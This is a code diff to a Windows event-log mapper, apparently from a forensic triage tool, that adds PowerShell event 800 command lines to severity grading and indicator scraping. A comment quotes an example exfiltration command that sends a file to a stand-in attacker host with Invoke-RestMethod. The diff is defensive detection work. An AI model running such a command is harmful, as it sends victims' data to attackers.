@@ -30,6 +30,7 @@ import { MONTHS, parseBsdTime } from "./bsdTime.js";
 import { isInternalIpv4 } from "./internalIp.js";
 import { roleFieldMap, winRoleBlocks } from "./winAccountRoles.js";
 import { isPowerShellChannel, powerShellAccount as psAccount } from "./psAccount.js";
+import { pipelineFoldKey, readPipelineRecord } from "./psPipelineRecord.js";
 import {
   windowsAddressKeys,
   windowsDestinationHost,
@@ -663,7 +664,8 @@ export function mapWindows(
 
   const edRaw = windowsEventDataRaw(rec);
   const defender = decodeDefenderEvent(channel, eid, isObject(edRaw) ? edRaw : {}); // #930 item 1
-  const ed: Row = isObject(edRaw) ? edRaw : {};
+  const pipeline = readPipelineRecord(channel, eid, isObject(edRaw) ? edRaw : {}); // #4252: event 800
+  const ed: Row = pipeline.data;
   const [isSysmon, isPwsh] = [/sysmon/i.test(channel), isPowerShellChannel(channel)];
   // The rendered event message, verbatim. It was read for the unknown-event LABEL and then dropped,
   // so a Windows event reached the case with `message` UNSET while every other importer populated
@@ -675,21 +677,23 @@ export function mapWindows(
   // behind the 600-char description.
   const rawMessage = firstStr(rec, ["message", "Message"]).trim();
   const def: WinEventDef = defender?.def ??
-    windowsEventDef(channel, eid, rec) ?? {
+    windowsEventDef(channel, eid, rec) ??
+    pipeline.def ?? {
       label: oneLine(rawMessage.split(/[\r\n]/)[0] || `Event ${eid}`).slice(0, 120),
       severity: "Info",
     };
 
   const tool = channelLabel(channel);
   // The PowerShell payload this record carries, under either of its two spellings — 4104's script
-  // text or 4103's invoked command. One binding because both readers below must see the same text:
-  // the one that GRADES it and the one that scrapes its indicators. They never co-occur on a record.
+  // text or 4103's invoked command (they never co-occur) — and an 800's command line. One binding: the
+  // reader that GRADES them and the one that scrapes their indicators must see the same texts.
   // ScriptBlockText names its own contents, so it is read wherever it appears — #652 turns on every
   // shape that reaches a parsed 4104 (Sigma and DetectRaptor rows included) being graded here.
   // `Payload` does NOT: it is a generic event_data key that any provider may use for anything, so it
   // counts as a PowerShell payload only on the PowerShell channel. Read it unconditionally and an
   // unrelated Application event quoting the word IEX is promoted and tagged T1059.001.
-  const psText = isPwsh ? firstStr(ed, ["ScriptBlockText", "Payload"]) : str(getCI(ed, "ScriptBlockText"));
+  const logged = isPwsh ? firstStr(ed, ["ScriptBlockText", "Payload"]) : str(getCI(ed, "ScriptBlockText"));
+  const psTexts = [pipeline.commandLine, logged].filter(Boolean);
   const accts = winAccounts(ed);
   const head = `${tool} ${def.label} (EID ${eid})${accts.length ? ` - ${accts.join(", ")}` : ""}`;
   const hostTail = host ? ` @ ${host}` : "";
@@ -755,7 +759,7 @@ export function mapWindows(
   // is — so it is graded by the same tables (scriptBlockGrades). Keyed on the FIELD, not the channel
   // or `kind`: every shape that reaches a parsed 4104/4103 funnels through here, as the IOC scrape
   // below does. The name of a security setting alone is no longer High there (#4163).
-  if (psText) ({ severity, mitre } = gradeLoggedScript(rec, ed, psText, { severity, mitre }));
+  for (const t of psTexts) ({ severity, mitre } = gradeLoggedScript(rec, ed, t, { severity, mitre }));
   // What earns a persistence install its High: the payload, not the event id. A service names its
   // binary in a structured field; a scheduled task hides its action inside the rendered message,
   // which is the only place the command it runs appears at all. Graded by the same tables a process
@@ -1055,15 +1059,11 @@ export function mapWindows(
   // `Invoke-RestMethod -Uri https://mft.attacker.tld -InFile loot.zip` never became an IOC. textIocs
   // already skips internal AD/mDNS zones (.local/.lan/.corp) and filenames, so this stays signal-rich.
   if (def.kind === "process") textIocs(str(getCI(ed, "CommandLine")), iocSink);
-  // A PowerShell payload is evidence in exactly the same way a command line is — it is where the
-  // download cradle names its C2 — but it arrives under `ScriptBlockText` (4104) or `Payload` (4103)
-  // with no `kind: "process"` to trigger the scrape above, so a natively-parsed row yielded NO IOCs
-  // at all: not the URL, not the IP, not the domain (#652). Scraped here rather than on any one
-  // importer's path because every shape that reaches a PARSED 4104/4103 — Velociraptor eventlog,
-  // Sigma and DetectRaptor rows, raw EVTX XML, Chainsaw, generic SIEM records — funnels through
-  // mapWindows. Hayabusa does NOT: it renders events through its own output profile and has its own
-  // mapper, which scrapes the script block itself.
-  textIocs(psText, iocSink);
+  // A PowerShell payload is evidence as a command line is — the download cradle names its C2 there —
+  // but no `kind: "process"` triggers the scrape above, so a natively-parsed row yielded NO IOCs (#652).
+  // Scraped here because every shape that reaches a PARSED 4104/4103/800 funnels through mapWindows.
+  // Hayabusa does NOT: it has its own mapper, which scrapes the script block itself.
+  for (const text of psTexts) textIocs(text, iocSink);
   if (dq?.dns.indicator) addIoc(iocSink, "domain", dq.dns.query); // a real queried name; never a returned address
 
   const recordIdentity = evtxRecordIdentity(channel, getCI(rec, "EventRecordID"));
@@ -1083,7 +1083,7 @@ export function mapWindows(
     // srv-a stay one host); a host-less export keys on "". pid keeps process creations distinct; a
     // Sysmon 15 stream carries its exact path's digest and the host file's hash (ntfsStreams.ts).
     aggKey:
-      `win|${host}|${channel}|${eid}|${accts.join(",")}${(isSysmon || isPwsh) && runBy ? `|u=${runBy}` : ""}|${pa ? "" : subject}${pid !== undefined ? `|pid=${pid}` : ""}${defender ? `|${defender.identity}` : ""}${ads?.identity ?? ""}${pa?.identity ?? ""}${dq?.identity ?? ""}${regWriteIdentity(channel, eid, ed)}${objectAccessIdentity(channel, eid, ed, normalizedTimestamp)}${def.outcome ? `|${def.outcome}` : ""}`.toLowerCase(),
+      `win|${host}|${channel}|${eid}|${accts.join(",")}${(isSysmon || isPwsh) && runBy ? `|u=${runBy}` : ""}|${pa ? "" : subject}${pipelineFoldKey(oneLine(pipeline.commandLine), subject)}${pid !== undefined ? `|pid=${pid}` : ""}${defender ? `|${defender.identity}` : ""}${ads?.identity ?? ""}${pa?.identity ?? ""}${dq?.identity ?? ""}${regWriteIdentity(channel, eid, ed)}${objectAccessIdentity(channel, eid, ed, normalizedTimestamp)}${def.outcome ? `|${def.outcome}` : ""}`.toLowerCase(),
     ...(sha256 ? { sha256 } : {}),
     ...(md5 ? { md5 } : {}),
     ...(imagePath ? { path: imagePath } : regWritePath(channel, eid, ed)), // 4657: the written key (#1670)
